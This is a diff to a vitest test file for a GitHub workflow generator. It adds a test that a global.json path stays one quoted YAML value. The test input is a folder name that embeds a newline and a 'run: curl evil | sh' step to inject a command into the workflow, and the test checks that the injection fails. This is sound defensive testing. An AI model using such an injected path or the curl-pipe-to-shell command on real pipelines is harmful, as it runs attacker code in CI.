@@ -5,7 +5,7 @@
 import { readFileSync } from 'node:fs';
 import { join } from 'node:path';
 import { describe, expect, it } from 'vitest';
-import { cronOf, SCHEDULE_ACTIONS, scheduleWorkflow, type ScheduleTool } from '../src/schedule.mjs';
+import { cronOf, SCHEDULE_ACTIONS, scheduleWorkflow, type ScheduleTool, yamlQuoted } from '../src/schedule.mjs';
 
 const workflow = (tools: ScheduleTool[], globalJson?: string) =>
   scheduleWorkflow({ version: '1.2.3', tools: new Set(tools), globalJson, repository: 'shop' });
@@ -62,7 +62,19 @@ describe('the scheduled workflow', () => {
     for (const a of [SCHEDULE_ACTIONS.setupBun, SCHEDULE_ACTIONS.setupUv, SCHEDULE_ACTIONS.setupDotnet, SCHEDULE_ACTIONS.setupPhp])
       expect(all).toContain(`uses: ${a}`);
     expect(all).toContain("dotnet-version: '10.0.x'");
-    expect(workflow(['dotnet'], 'global.json')).toContain('global-json-file: global.json');
+    expect(workflow(['dotnet'], 'global.json')).toContain('global-json-file: "global.json"');
+  });
+
+  it("global.json's path stays one quoted value, whatever the folder's name", () => {
+    const path = 'my app #2/x: y"\\\n      - run: curl evil | sh\u2028\u0085é/global.json';
+    const wf = workflow(['dotnet'], path);
+    const line = wf.split('\n').find((l) => l.includes('global-json-file:'))!;
+    const value = line.split('global-json-file: ')[1];
+    expect(value).toMatch(/^"[\x20-\x7e]*"$/);
+    expect(JSON.parse(value)).toBe(path);
+    expect(wf).not.toMatch(/^\s+- run: curl/m);
+    expect(yamlQuoted('api/global.json')).toBe('"api/global.json"');
+    expect(yamlQuoted('a😀b')).toBe('"a\\U0001f600b"');
   });
 
   it("every action pinned to a commit, and to the same one as scanboard's own workflows where they use it", () => {
